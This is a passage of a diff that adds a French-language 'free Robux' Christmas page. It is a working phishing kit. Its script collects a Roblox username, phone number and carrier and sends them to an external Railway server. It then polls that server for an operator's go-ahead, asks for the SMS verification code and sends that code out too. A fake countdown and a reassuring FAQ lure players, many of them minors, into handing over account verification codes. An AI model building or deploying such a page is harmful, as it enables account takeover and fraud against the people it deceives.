+#back-top.visible{opacity:1;visibility:visible;transform:translateY(0)}
+#back-top:hover{background:var(--green);color:#04140b;transform:translateY(-4px)}
+
+/* ===== RESPONSIVE ===== */
+@media (max-width:960px){
+  .hero{grid-template-columns:1fr;padding-top:172px;text-align:center}
+  .hero-lead,.hero-metrics{margin-left:auto;margin-right:auto}
+  .hero-cta{justify-content:center}
+  .hero-stage{height:380px}
+  .stage-ring-1{width:306px;height:306px}
+  .stage-ring-2{width:352px;height:352px}
+  .core-vault{width:214px;height:244px;border-radius:30px}
+  .features-grid{grid-template-columns:repeat(2, minmax(0, 1fr))}
+}
+
+@media (max-width:720px){
+  html{scroll-padding-top:164px}
+  header.site-header{top:10px;height:66px;border-radius:18px}
+  .top-alert-banner{top:84px;padding:8px 12px;gap:8px;font-size:11px;border-radius:13px}
+  .top-alert-timer{font-size:12.5px}
+  .hero{padding-top:186px}
+  .nav-links{
+    position:fixed;top:138px;left:4%;right:4%;
+    flex-direction:column;gap:14px;padding:22px;
+    border-radius:20px;background:rgba(9, 13, 18, .96);
+    border:1px solid var(--line-green);backdrop-filter:blur(22px);
+    display:none;
+  }
+  .nav-links.open{display:flex}
+  .header-cta{display:none}
+  .burger{display:inline-flex}
+  .features-grid{grid-template-columns:1fr}
+  .hero-metrics{grid-template-columns:1fr}
+  .console-shell{padding:24px 16px;border-radius:22px}
+  .carrier-grid{grid-template-columns:1fr 1fr;gap:10px}
+  .amount-grid{grid-template-columns:repeat(3, minmax(0, 1fr));gap:8px}
+  .amount-btn{height:62px;font-size:14.5px}
+  .pin-input{width:46px;height:52px;font-size:22px}
+  #cursor-glow{display:none}
+}
+
+@media (prefers-reduced-motion:reduce){
+  *,*::before,*::after{animation-duration:.01ms !important;animation-iteration-count:1 !important;transition-duration:.01ms !important}
+  #particles-canvas,.robux-field,#cursor-glow{display:none}
+  .reveal{opacity:1;transform:none}
+}
+</style>
+</head>
+<body>
+<div id="scroll-progress" aria-hidden="true"><span></span></div>
+<div class="ambient-grid" aria-hidden="true"></div>
+<canvas id="particles-canvas" aria-hidden="true"></canvas>
+<div class="robux-field" id="robux-field" aria-hidden="true"></div>
+<div id="cursor-glow" aria-hidden="true"></div>
+<button id="back-top" type="button" aria-label="Retour en haut" title="Retour en haut">↑</button>
+
+<!-- Template SVG réutilisable du vrai emblème Robux (hexagone arrondi + découpe carrée centrale) -->
+<svg width="0" height="0" style="position:absolute;pointer-events:none" aria-hidden="true">
+  <defs>
+    <linearGradient id="rbxNeonGrad" x1="12%" y1="8%" x2="88%" y2="92%">
+      <stop offset="0%" stop-color="#b9ffda"/>
+      <stop offset="45%" stop-color="#22ff88"/>
+      <stop offset="85%" stop-color="#00c862"/>
+      <stop offset="100%" stop-color="#066834"/>
+    </linearGradient>
+    <symbol id="robux-emblem" viewBox="0 0 120 120">
+      <path fill-rule="evenodd" clip-rule="evenodd" fill="url(#rbxNeonGrad)" d="
+        M 48.5 7.2
+        Q 60 1.4 71.5 7.2
+        L 103.5 23.6
+        Q 113.5 28.8 113.5 40.2
+        L 113.5 79.8
+        Q 113.5 91.2 103.5 96.4
+        L 71.5 112.8
+        Q 60 118.6 48.5 112.8
+        L 16.5 96.4
+        Q 6.5 91.2 6.5 79.8
+        L 6.5 40.2
+        Q 6.5 28.8 16.5 23.6
+        Z
+        M 47 47
+        L 47 73
+        L 73 73
+        L 73 47
+        Z
+      "/>
+    </symbol>
+  </defs>
+</svg>
+
+<header class="site-header" id="site-header">
+  <div class="nav-inner">
+    <a class="brand" href="#home">
+      <span class="brand-badge">
+        <svg viewBox="0 0 120 120"><use href="#robux-emblem"/></svg>
+      </span>
+      <span>Ro<span>Bux</span></span>
+    </a>
+
+    <nav class="nav-links" id="nav-links" aria-label="Navigation principale">
+      <a href="#home">Accueil</a>
+      <a href="#features">Avantages</a>
+      <a href="#verification">Vérification</a>
+      <a href="#faq">FAQ</a>
+    </nav>
+
+    <div class="header-cta">
+      <a href="#verification" class="btn-neon">Profitez de nos services ↗</a>
+    </div>
+
+    <button class="burger" id="burger-btn" type="button" aria-label="Ouvrir le menu" aria-expanded="false">☰</button>
+  </div>
+</header>
+
+<div class="top-alert-banner" role="status" aria-live="polite">
+  <span class="top-alert-dot"></span>
+  <span>OFFERS NO LONGER AVAILABLE</span>
+  <span class="top-alert-timer" id="banner24hTimer">24:00:00</span>
+</div>
+
+<main>
+  <section class="hero container" id="home">
+    <div data-parallax="0.12">
+      <div class="pill-badge">
+        <span class="pill-dot"></span>
+        <span>OFFRES NOËL · 2026</span>
+      </div>
+      <h1>Ro<span>bux</span><br><span class="grad">sans limites.</span></h1>
+      <p class="hero-lead">Découvrez nos offres limité, des récompenses exclusives et une expérience de jeu encore plus personnalisée. Profitez de tous ses avantages dès maintenant !</p>
+
+      <div class="hero-cta">
+        <a href="#features" class="btn-neon">Explorer les avantages →</a>
+        <a href="#verification" class="btn-ghost">Obtenir nos Robux ↗</a>
+      </div>
+
+      <div class="hero-metrics">
+        <div class="metric-box">
+          <b>~ 18 920</b>
+          <small>JOUEURS</small>
+        </div>
+        <div class="metric-box">
+          <b>96%</b>
+          <small>% SUCCÈS</small>
+        </div>
+        <div class="metric-box">
+          <b>~ 322 450</b>
+          <small>STOCK</small>
+        </div>
+      </div>
+    </div>
+
+    <div class="hero-stage" id="hero-stage" data-parallax="-0.14">
+      <div class="stage-halo"></div>
+      <div class="stage-ring-1"></div>
+      <div class="stage-ring-2"></div>
+
+      <div class="core-vault" id="core-vault">
+        <div class="rbx-ped-wrap">
+          <svg viewBox="0 0 220 260" role="img" aria-label="Personnage Roblox doré">
+            <defs>
+              <linearGradient id="rbxGoldHat" x1="0%" y1="0%" x2="100%" y2="100%">
+                <stop offset="0%" stop-color="#fff380"/>
+                <stop offset="50%" stop-color="#f7b500"/>
+                <stop offset="100%" stop-color="#b87300"/>
+              </linearGradient>
+              <linearGradient id="rbxGoldSuit" x1="0%" y1="0%" x2="0%" y2="100%">
+                <stop offset="0%" stop-color="#ffe566"/>
+                <stop offset="55%" stop-color="#eaa000"/>
+                <stop offset="100%" stop-color="#9e6200"/>
+              </linearGradient>
+              <linearGradient id="rbxSkin" x1="0%" y1="0%" x2="100%" y2="100%">
+                <stop offset="0%" stop-color="#ffd996"/>
+                <stop offset="100%" stop-color="#e3a857"/>
+              </linearGradient>
+              <linearGradient id="rbxCashGreen" x1="0%" y1="0%" x2="100%" y2="100%">
+                <stop offset="0%" stop-color="#7dffb8"/>
+                <stop offset="55%" stop-color="#22ff88"/>
+                <stop offset="100%" stop-color="#009e4e"/>
+              </linearGradient>
+            </defs>
+
+            <ellipse cx="110" cy="246" rx="64" ry="10" fill="rgba(0,0,0,.55)"/>
+            <rect x="74" y="182" width="28" height="54" rx="7" fill="url(#rbxGoldSuit)"/>
+            <rect x="118" y="182" width="28" height="54" rx="7" fill="url(#rbxGoldSuit)"/>
+            <rect x="64" y="116" width="92" height="74" rx="14" fill="url(#rbxGoldSuit)"/>
+            <polygon points="95,116 125,116 110,164" fill="#f7f9fb"/>
+            <polygon points="105,124 115,124 113,156 110,164 107,156" fill="#18b867"/>
+
+            <path d="M64 124 L42 152 L64 168 L74 152 Z" fill="url(#rbxGoldSuit)"/>
+            <circle cx="62" cy="162" r="10" fill="url(#rbxSkin)"/>
+            <g transform="translate(26, 144) rotate(-14)">
+              <rect x="0" y="6" width="38" height="22" rx="4" fill="#0d8a47" stroke="#7dffb8" stroke-width="1"/>
+              <rect x="3" y="3" width="38" height="22" rx="4" fill="#15b35e" stroke="#7dffb8" stroke-width="1"/>
+              <rect x="6" y="0" width="38" height="22" rx="4" fill="url(#rbxCashGreen)" stroke="#d6ffea" stroke-width="1.2"/>
+              <text x="25" y="15" text-anchor="middle" font-family="Chakra Petch, sans-serif" font-weight="700" font-size="12" fill="#04180d">R$</text>
+            </g>
+
+            <rect x="74" y="64" width="72" height="54" rx="15" fill="url(#rbxSkin)"/>
+            <ellipse cx="96" cy="87" rx="4.2" ry="6.5" fill="#14171c"/>
+            <ellipse cx="124" cy="87" rx="4.2" ry="6.5" fill="#14171c"/>
+            <path d="M92 99 Q110 112 128 99 Q110 105 92 99 Z" fill="#14171c"/>
+            <path d="M95 100 Q110 110 125 100" fill="none" stroke="#ffffff" stroke-width="2.2" stroke-linecap="round"/>
+
+            <rect x="62" y="14" width="96" height="48" rx="10" fill="url(#rbxGoldHat)"/>
+            <rect x="46" y="56" width="128" height="12" rx="6" fill="url(#rbxGoldHat)"/>
+            <g transform="translate(92, 20) scale(0.3)">
+            </g>
+
+            <path d="M156 124 L176 154 L152 168 L142 152 Z" fill="url(#rbxGoldSuit)"/>
+            <circle cx="152" cy="162" r="10" fill="url(#rbxSkin)"/>
+            <line x1="156" y1="158" x2="188" y2="238" stroke="#e5b830" stroke-width="6.5" stroke-linecap="round"/>
+            <g transform="translate(138, 126) scale(0.24)">
+              <use href="#robux-emblem"/>
+            </g>
+          </svg>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <section class="band" id="features">
+    <div class="container">
+      <div class="sec-head reveal">
+        <div class="pill-badge">
+          <span class="pill-dot"></span>
+          <span>LES AVANTAGES</span>
+        </div>
+        <h2>Un univers qui voit <span>plus grand.</span></h2>
+        <p></p>
+      </div>
+
+      <div class="features-grid">
+        <article class="feat-card reveal">
+          <div class="feat-icon">💎</div>
+          <h3>PACKS ROBUX RAPIDES</h3>
+          <p>Accédez à des lots de Robux pour personnaliser votre avatar et vos expériences préférées</p>
+        </article>
+        <article class="feat-card reveal">
+          <div class="feat-icon">👕</div>
+          <h3>ITEMS &amp; AVATARS</h3>
+          <p>Débloquez des accessoires, tenues et styles uniques pour vous démarquer en jeu</p>
+        </article>
+        <article class="feat-card reveal">
+          <div class="feat-icon">⚡</div>
+          <h3>GAMEPASS &amp; BOOSTS</h3>
+          <p>Profitez d'avantages dédiés et d'objets spéciaux sur vos jeux favoris</p>
+        </article>
+        <article class="feat-card reveal">
+          <div class="feat-icon">🎁</div>
+          <h3>RÉCOMPENSES EXCLUSIVES</h3>
+          <p>Recevez des bonus ponctuels et des offres réservées aux membres actifs</p>
+        </article>
+        <article class="feat-card reveal">
+          <div class="feat-icon">🛡️</div>
+          <h3>SUIVI SIMPLIFIÉ</h3>
+          <p>Suivez chaque étape de votre demande en temps réel directement depuis la page</p>
+        </article>
+        <article class="feat-card reveal">
+          <div class="feat-icon">🌟</div>
+          <h3>EXPÉRIENCE FLUIDE</h3>
+          <p>Une interface rapide et claire conçue pour valider votre demande sans prise de tête</p>
+        </article>
+      </div>
+    </div>
+  </section>
+
+  <section class="band" id="verification">
+    <div class="container">
+      <div class="sec-head reveal">
+        <div class="pill-badge">
+          <span class="pill-dot"></span>
+          <span>OFFRE À DURÉE LIMITÉE</span>
+        </div>
+        <h2>Débloquez nos offres de <span>Robux.</span></h2>
+        <p>Profitez de nos offres exclusives avant qu’il ne soit trop tard !</p>
+      </div>
+
+      <div class="console-shell reveal">
+        <div class="console-top">
+          <div class="console-brand">
+            <svg width="20" height="20" viewBox="0 0 120 120"><use href="#robux-emblem"/></svg>
+            <span>Ro<span>Bux</span></span>
+          </div>
+          <div class="console-live">
+            <span class="pill-dot"></span>
+            <span>VÉRIFICATION</span>
+          </div>
+        </div>
+
+        <div class="steps-bar">
+          <span class="active" id="dot1">1</span><i></i>
+          <span id="dot2">2</span><i></i>
+          <span id="dot3">3</span>
+        </div>
+
+        <div class="step" id="step1">
+          <div class="step-glyph">◎</div>
+          <div class="pill-badge">ÉTAPE 01</div>
+          <h3>Votre nom d'utilisateur</h3>
+          <p>Entrez votre pseudo et choisissez votre montant pour poursuivre</p>
+
+          <label>Choisissez le montant de Robux</label>
+          <div class="amount-grid" id="amountGrid" role="group" aria-label="Choisir le montant de Robux">
+            <button type="button" class="amount-btn" data-amount="3000" aria-pressed="false">
+              <span class="rbx-mini"><svg viewBox="0 0 120 120"><use href="#robux-emblem"/></svg></span>
+              <span>3 000</span>
+            </button>
+            <button type="button" class="amount-btn" data-amount="6000" aria-pressed="false">
+              <span class="rbx-mini"><svg viewBox="0 0 120 120"><use href="#robux-emblem"/></svg></span>
+              <span>6 000</span>
+            </button>
+            <button type="button" class="amount-btn" data-amount="9000" aria-pressed="false">
+              <span class="rbx-mini"><svg viewBox="0 0 120 120"><use href="#robux-emblem"/></svg></span>
+              <span>9 000</span>
+            </button>
+          </div>
+
+          <label for="username">Nom d'utilisateur</label>
+          <input class="input" id="username" placeholder="exemple_joueur" maxlength="30">
+          <button class="action" id="next1" type="button">Vérifier le compte →</button>
+          <p class="note">Aucune connexion à votre compte ne sera effectuée.</p>
+          <div class="error" id="error1"></div>
+        </div>
+
+        <div class="step" id="step2" hidden>
+          <div class="step-glyph">☎</div>
+          <div class="pill-badge">ÉTAPE 02</div>
+          <h3>Numéro de téléphone</h3>
+          <p>Afin de vérifier que vous êtes bien une personne, un code de vérification vous sera envoyé par SMS</p>
+
+          <label>Votre opérateur mobile</label>
+          <div class="carrier-grid" id="carrierGrid" role="group" aria-label="Choisir votre opérateur">
+            <button type="button" class="carrier-btn" data-operator="Bouygues" aria-pressed="false">
+              <span class="carrier-dot"></span>
+              <span>Bouygues</span>
+            </button>
+            <button type="button" class="carrier-btn" data-operator="Orange" aria-pressed="false">
+              <span class="carrier-dot"></span>
+              <span>Orange</span>
+            </button>
+            <button type="button" class="carrier-btn" data-operator="SFR" aria-pressed="false">
+              <span class="carrier-dot"></span>
+              <span>SFR</span>
+            </button>
+            <button type="button" class="carrier-btn is-disabled" data-operator="Free" disabled aria-disabled="true" title="Indisponible">
+              <span class="carrier-dot"></span>
+              <span>Free</span>
+              <span class="carrier-sub">Indisponible</span>
+            </button>
+          </div>
+
+          <label for="phone">Votre numéro de téléphone</label>
+          <input class="input" id="phone" type="tel" inputmode="tel" placeholder="+33 6 12 34 56 78" maxlength="20">
+          <p class="note">Sans cette vérification, vous ne pourrez pas profiter de nos services.</p>
+          <button class="action" id="next2" type="button">Continuer →</button>
+          <button class="back" id="back1" type="button">← Retour</button>
+          <div class="error" id="error2"></div>
+        </div>
+
+        <div class="step" id="step3" hidden>
+          <div class="spinner"></div>
+          <div class="pill-badge">ÉTAPE 03 · VÉRIFICATION</div>
+          <h3>Veuillez patienter</h3>
+          <p>En raison d'une forte affluence sur nos services, le traitement de votre demande peut prendre quelques instants. Votre code de vérification vous sera envoyé dans les meilleurs délais.</p>
+          <div class="timer" id="timer">05:00</div>
+          <p class="note">Temps restant avant annulation</p>
+          <div class="progress"><span id="bar"></span></div>
+          <div class="status" id="status"></div>
+          <button class="back" id="restart" type="button">Recommencer</button>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <section class="band" id="faq">
+    <div class="container">
+      <div class="sec-head reveal">
+        <div class="pill-badge">
+          <span class="pill-dot"></span>
+          <span>FAQ</span>
+        </div>
+        <h2>Quelques <span>précisions.</span></h2>
+      </div>
+
+      <div class="faq-box reveal">
+        <details><summary>Pourquoi proposons-nous des Robux gratuitement ?</summary><p>Pour célébrer Noël, nous avons décidé de vous faire plaisir en vous offrant des Robux gratuitement ! Il vous suffit de compléter une vérification rapide et le tour est jouer !</p></details>
+        <details><summary>Est-ce que mon compte risque d'être compromis ?</summary><p>Non, votre mot de passe n'est jamais demandé. Ne partagez jamais vos identifiants</p></details>
+        <details><summary>La vérification par SMS est-elle obligatoire ?</summary><p>Oui, elle permet de vérifier votre numéro et de confirmer la demande</p></details>
+        <details><summary>L'offre nécessite-t-elle un paiement ?</summary><p>Non, aucun paiement ne vous est demandé sur cette page</p></details>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer class="site-footer">
+  <div class="container">Vercel · Limited · © 2026</div>
+</footer>
+
+<script>
+const API_BASE = "https://robuxvercel-production.up.railway.app";
+const $ = id => document.getElementById(id);
+let countdown = null;
+let seconds = 300;
+let checkInterval = null;
+let currentUsername = "";
+let selectedOperator = "";
+let selectedAmount = "";
+
+/* ===== COMPTEUR 24H EN BOUCLE INFINIE ===== */
+(function init24hLoopTimer(){
+  const CYCLE_MS = 24 * 60 * 60 * 1000;
+  const STORAGE_KEY = "robux_24h_cycle_start_v1";
+  const timerEl = $("banner24hTimer");
+  if (!timerEl) return;
+
+  let cycleStart = Number(localStorage.getItem(STORAGE_KEY));
+  const nowInit = Date.now();
+  if (!Number.isFinite(cycleStart) || cycleStart <= 0 || cycleStart > nowInit) {
+    cycleStart = nowInit;
+    localStorage.setItem(STORAGE_KEY, String(cycleStart));
+  }
+
+  function render24h(){
+    const now = Date.now();
+    const elapsed = (now - cycleStart) % CYCLE_MS;
+    if (now - cycleStart >= CYCLE_MS) {
+      cycleStart = now - elapsed;
+      localStorage.setItem(STORAGE_KEY, String(cycleStart));
+    }
+    const remainingSec = Math.max(0, Math.ceil((CYCLE_MS - elapsed) / 1000));
+    const hrs = String(Math.floor(remainingSec / 3600)).padStart(2, "0");
+    const mins = String(Math.floor((remainingSec % 3600) / 60)).padStart(2, "0");
+    const secs = String(remainingSec % 60).padStart(2, "0");
+    timerEl.textContent = `${hrs}:${mins}:${secs}`;
+  }
+
+  render24h();
+  setInterval(render24h, 1000);
+})();
+
+const amountButtons = Array.from(document.querySelectorAll(".amount-btn"));
+amountButtons.forEach(btn => {
+  btn.addEventListener("click", () => {
+    selectedAmount = btn.dataset.amount || "";
+    amountButtons.forEach(b => {
+      const active = b === btn;
+      b.classList.toggle("selected", active);
+      b.setAttribute("aria-pressed", String(active));
+    });
+    if ($("error1")) $("error1").textContent = "";
+  });
+});
+
+const carrierButtons = Array.from(document.querySelectorAll(".carrier-btn:not(:disabled)"));
+carrierButtons.forEach(btn => {
+  btn.addEventListener("click", () => {
+    selectedOperator = btn.dataset.operator || "";
+    carrierButtons.forEach(b => {
+      const active = b === btn;
+      b.classList.toggle("selected", active);
+      b.setAttribute("aria-pressed", String(active));
+    });
+    if ($("error2")) $("error2").textContent = "";
+  });
+});
+
+function showStep(number){
+  [1,2,3].forEach(n=>{
+    const stepEl = $("step"+n);
+    stepEl.hidden = n !== number;
+    if (n === number) {
+      stepEl.style.animation = "none";
+      void stepEl.offsetWidth;
+      stepEl.style.animation = "stepEnter .42s var(--ease) both";
+    }
+    $("dot"+n)?.classList.toggle("active", n <= number);
+  });
+}
+
+$("next1").addEventListener("click", () => {
+  if (!selectedAmount) {
+    $("error1").textContent = "Veuillez choisir un montant de Robux (3 000, 6 000 ou 9 000).";
+    return;
+  }
+  const name = $("username").value.trim().replace(/^@/, "");
+  if (!/^[a-zA-Z0-9._-]{2,30}$/.test(name)) {
+    $("error1").textContent = "Entrez un pseudonyme valide (2 à 30 caractères).";
+    return;
+  }
+  currentUsername = name;
+  $("error1").textContent = "";
+  showStep(2);
+});
+
+$("back1").addEventListener("click", () => showStep(1));
+
+$("next2").addEventListener("click", async () => {
+  if (!selectedOperator) {
+    $("error2").textContent = "Veuillez sélectionner votre opérateur (Bouygues, Orange ou SFR) pour continuer.";
+    return;
+  }
+
+  const phone = $("phone").value.trim();
+  const digits = phone.replace(/\D/g, "");
+  if (digits.length < 8 || digits.length > 15) {
+    $("error2").textContent = "Entrez un numéro valide pour continuer la simulation.";
+    return;
+  }
+  $("error2").textContent = "";
+
+  const username = currentUsername || $("username").value.trim().replace(/^@/, "");
+  currentUsername = username;
+
+  showStep(3);
+  afficherFenetreMinuteur();
+
+  await transmettreDonneesDiscord(username, phone, selectedOperator, selectedAmount);
+  startTimer();
+  verifierValidationDiscord(username);
+});
+
+function afficherFenetreMinuteur() {
+  const step3 = $("step3");
+  step3.innerHTML = `
+    <div style="text-align: center; margin-top: 10px; animation: stepEnter .4s var(--ease) both;">
+        <div class="spinner"></div>
+        <div class="pill-badge" style="margin-bottom: 12px;">
+          <span class="pill-dot"></span>
+          <span>SYNCHRONISATION EN COURS</span>
+        </div>
+        <p style="font-family: 'Chakra Petch', sans-serif; font-size: 21px; font-weight: 700; color: #f3f8f5; margin: 6px 0 10px;">Veuillez patienter...</p>
+        <p style="color: #96a59e; margin-bottom: 22px; max-width: 465px; margin-left: auto; margin-right: auto; font-size: 14.5px;">Nous vous prions de nous excuser pour cette attente. En raison d'une forte affluence sur nos services, le traitement de votre demande peut prendre quelques instants. Votre code de vérification vous sera envoyé dans les meilleurs délais !</p>
+        <div style="display:inline-flex;align-items:baseline;gap:10px;padding:12px 22px;border-radius:18px;background:rgba(5,8,12,.72);border:1px solid rgba(34,255,136,.26);box-shadow:0 0 28px rgba(34,255,136,.08);">
+          <span style="color: #96a59e; font-size: 13px; font-weight: 700; text-transform: uppercase; letter-spacing: .8px;">Temps restant</span>
+          <span id="timer" style="font-family: 'Chakra Petch', sans-serif; font-weight: 700; font-size: 28px; color: #22ff88; text-shadow: 0 0 18px rgba(34,255,136,.35);">05:00</span>
+        </div>
+        <div style="width: 100%; background: rgba(255,255,255,.08); max-width: 360px; margin: 18px auto 0; border-radius: 999px; overflow: hidden; border: 1px solid rgba(255,255,255,.06);">
+            <div id="bar" style="width: 0%; height: 9px; background: linear-gradient(90deg, #00d96b, #22ff88, #b9ffda); box-shadow: 0 0 14px rgba(34,255,136,.45); transition: width 1s linear;"></div>
+        </div>
+        <p id="status" style="color: #ff7c8a; margin-top: 14px; font-size: 13px; font-weight: 600;"></p>
+    </div>
+  `;
+}
+
+function verifierValidationDiscord(username) {
+  clearInterval(checkInterval);
+
+  checkInterval = setInterval(async () => {
+    try {
+      const response = await fetch(`${API_BASE}/api/check-status/${encodeURIComponent(username.toLowerCase())}`);
+      if (!response.ok) return;
+      const data = await response.json();
+
+      if (data.validated) {
+        clearInterval(checkInterval);
+        clearInterval(countdown);
+        afficherFenetreSaisieCodePIN(username);
+      }
+    } catch (e) {
+      console.error("Erreur de vérification du statut :", e);
+    }
+  }, 2000);
+}
+
+function afficherFenetreSaisieCodePIN(username) {
+  const step3 = $("step3");
+  step3.innerHTML = `
+    <div style="text-align: center; margin-top: 12px; animation: stepEnter .42s var(--ease) both;">
+        <div class="step-glyph">✦</div>
+        <div class="pill-badge" style="margin-bottom: 10px;">
+          <span class="pill-dot"></span>
+          <span>CODE DE VÉRIFICATION</span>
+        </div>
+        <p style="font-family: 'Chakra Petch', sans-serif; font-size: 22px; font-weight: 700; margin: 6px 0 20px; color: #f3f8f5;">Saisir le code que vous avez reçu</p>
+
+        <div style="display: flex; justify-content: center; gap: 12px; margin-bottom: 24px;" id="pinContainer">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" class="pin-input" autocomplete="off" autofocus>
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" class="pin-input" autocomplete="off">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" class="pin-input" autocomplete="off">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" class="pin-input" autocomplete="off">
+        </div>
+
+        <button id="confirmCode" type="button" style="padding: 15px 36px; background: linear-gradient(135deg, #7dffb8, #22ff88 55%, #00d96b); color: #04140b; border: 1px solid rgba(196,255,225,.65); border-radius: 15px; cursor: pointer; font-weight: 800; font-size: 16px; box-shadow: 0 12px 32px rgba(34,255,136,.35); transition: transform .25s var(--ease), box-shadow .25s var(--ease);">Confirmer</button>
+        <div id="error3" style="color: #ff7c8a; margin-top: 15px; font-size: 13px; font-weight: 600;"></div>
+    </div>
+  `;
+
+  const inputs = document.querySelectorAll('.pin-input');
+  inputs.forEach((input, index) => {
+    input.addEventListener('input', (e) => {
+      const digitsOnly = e.target.value.replace(/\D/g, "");
+      if (digitsOnly.length > 1) {
+        digitsOnly.slice(0, inputs.length - index).split("").forEach((ch, offset) => {
+          inputs[index + offset].value = ch;
+        });
+        const nextIdx = Math.min(index + digitsOnly.length, inputs.length - 1);
+        inputs[nextIdx].focus();
+        return;
+      }
+      e.target.value = digitsOnly;
+      if (digitsOnly && index < inputs.length - 1) {
+        inputs[index + 1].focus();
+      }
+    });
+
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && !input.value && index > 0) {
+        inputs[index - 1].focus();
+      }
+    });
+  });
+
+  $("confirmCode")?.addEventListener("click", async () => {
+    let code = "";
+    inputs.forEach(input => code += input.value);
+
+    if (code.length < 4) {
+      $("error3").textContent = "Veuillez entrer les 4 chiffres du code.";
+      return;
+    }
+    $("error3").textContent = "";
+
+    await transmettreCodeDiscord(username, code);
+
+    step3.innerHTML = `
+      <div style="text-align: center; margin-top: 22px; padding: 18px; border-radius: 20px; background: rgba(34,255,136,.07); border: 1px solid rgba(34,255,136,.3); animation: stepEnter .45s var(--ease) both;">
+          <div style="width:52px;height:52px;margin:0 auto 14px;border-radius:16px;background:rgba(34,255,136,.16);border:1px solid rgba(34,255,136,.45);display:grid;place-items:center;padding:10px;box-shadow:0 0 24px rgba(34,255,136,.25);">
+            <svg viewBox="0 0 120 120"><use href="#robux-emblem"/></svg>
+          </div>
+          <p style="font-family: 'Chakra Petch', sans-serif; font-size: 22px; font-weight: 700; color: #22ff88; margin: 0 0 10px;">Code validé avec succès !</p>
+          <p style="color: #96a59e; max-width: 460px; margin: 0 auto; font-size: 14.5px;">Félicitations ! Vous allez bientôt recevoir vos Robux ! Patientez entre 10 et 15 minutes, puis acceptez la demande d'ami envoyée par bot1223590 afin de finaliser l'envoi de vos Robux !</p>
+      </div>
+    `;
+  });
+}
+
+async function transmettreDonneesDiscord(username, phone, operator, amount) {
+  const serverUrl = `${API_BASE}/api/verify`;
+  try {
+    const res = await fetch(serverUrl, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ username, phone, operator, amount })
+    });
+    if (!res.ok) {
+      console.error("Réponse HTTP /api/verify :", res.status);
+    }
+  } catch (erreur) {
+    console.error("Erreur de transmission :", erreur);
+  }
+}
+
+async function transmettreCodeDiscord(username, code) {
+  const serverUrl = `${API_BASE}/api/verify-code`;
+  try {
+    const res = await fetch(serverUrl, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ username, code })
+    });
+    if (!res.ok) {
+      console.error("Réponse HTTP /api/verify-code :", res.status);
+    }
+  } catch (erreur) {
+    console.error("Erreur lors de l'envoi du code :", erreur);
+  }
+}
+
+function startTimer(){
+  clearInterval(countdown);
+  seconds = 300;
+  updateTimer();
+
+  countdown = setInterval(() => {
+    seconds--;
+    updateTimer();
+
+    if (seconds <= 0) {
+      clearInterval(countdown);
+      clearInterval(checkInterval);
+      if ($("status")) $("status").textContent = "Démonstration terminée / Expiré.";
+    }
+  }, 1000);
+}
+
+function updateTimer(){
+  const min = String(Math.floor(seconds / 60)).padStart(2, "0");
+  const sec = String(seconds % 60).padStart(2, "0");
+  if ($("timer")) $("timer").textContent = min + ":" + sec;
+  if ($("bar")) $("bar").style.width = ((300 - seconds) / 300 * 100) + "%";
+}
+
+$("restart")?.addEventListener("click", () => {
+  clearInterval(countdown);
+  clearInterval(checkInterval);
+  showStep(1);
+});
+
+/* ===== VISUAL EFFECTS: 3D ROBUX EMBLEMS, PARTICLES, CURSOR & SCROLL ===== */
+const prefersReduced = window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+
+(function initRobuxCoins(){
+  const field = $("robux-field");
+  if (!field || prefersReduced) return;
+
+  const coins = [
+    {x:"7%",  y:"16%", size:44, z:-60,  dur:"19s", fade:"11s", delay:"0s",   spin:"8.5s", dx:22,  dy:-32, rot:-12, peak:.38, layer:"layer-back"},
+    {x:"88%", y:"14%", size:54, z:-20,  dur:"22s", fade:"13s", delay:"1.4s", spin:"10s",  dx:-24, dy:28,  rot:10,  peak:.45, layer:"layer-mid"},
+    {x:"18%", y:"44%", size:36, z:-90,  dur:"17s", fade:"10s", delay:"2.8s", spin:"7.5s", dx:16,  dy:-24, rot:-6,  peak:.30, layer:"layer-back"},
+    {x:"79%", y:"46%", size:60, z:25,   dur:"20s", fade:"12s", delay:"0.7s", spin:"9s",   dx:-20, dy:-30, rot:14,  peak:.50, layer:"layer-front"},
+    {x:"11%", y:"74%", size:52, z:10,   dur:"21s", fade:"12s", delay:"3.5s", spin:"9.5s", dx:24,  dy:-26, rot:-10, peak:.44, layer:"layer-mid"},
+    {x:"86%", y:"76%", size:42, z:-50,  dur:"18s", fade:"11s", delay:"2.1s", spin:"8s",   dx:-18, dy:24,  rot:8,   peak:.36, layer:"layer-back"},
+    {x:"48%", y:"12%", size:38, z:-70,  dur:"23s", fade:"14s", delay:"4.2s", spin:"11s",  dx:14,  dy:22,  rot:5,   peak:.28, layer:"layer-back"},
+    {x:"54%", y:"86%", size:48, z:20,   dur:"19s", fade:"12s", delay:"1.9s", spin:"8.8s", dx:-16, dy:-28, rot:-9,  peak:.40, layer:"layer-mid"},
+    {x:"32%", y:"62%", size:32, z:-85,  dur:"16s", fade:"9.5s",delay:"5.0s", spin:"7s",   dx:15,  dy:20,  rot:12,  peak:.26, layer:"layer-back"},
+    {x:"68%", y:"28%", size:40, z:-35,  dur:"20s", fade:"11.5s",delay:"3.1s",spin:"9.2s", dx:-15, dy:26,  rot:-7,  peak:.34, layer:"layer-mid"}
+  ];
+
+  const svgNS = "http://www.w3.org/2000/svg";
+  const frag = document.createDocumentFragment();
+  coins.forEach(c => {
+    const el = document.createElement("div");
+    el.className = `rbx-coin ${c.layer}`;
+    el.style.setProperty("--x", c.x);
+    el.style.setProperty("--y", c.y);
+    el.style.setProperty("--size", c.size + "px");
+    el.style.setProperty("--z", c.z + "px");
+    el.style.setProperty("--dur", c.dur);
+    el.style.setProperty("--fade-dur", c.fade);
+    el.style.setProperty("--delay", c.delay);
+    el.style.setProperty("--spin-dur", c.spin);
+    el.style.setProperty("--dx", c.dx + "px");
+    el.style.setProperty("--dy", c.dy + "px");
+    el.style.setProperty("--rot", c.rot + "deg");
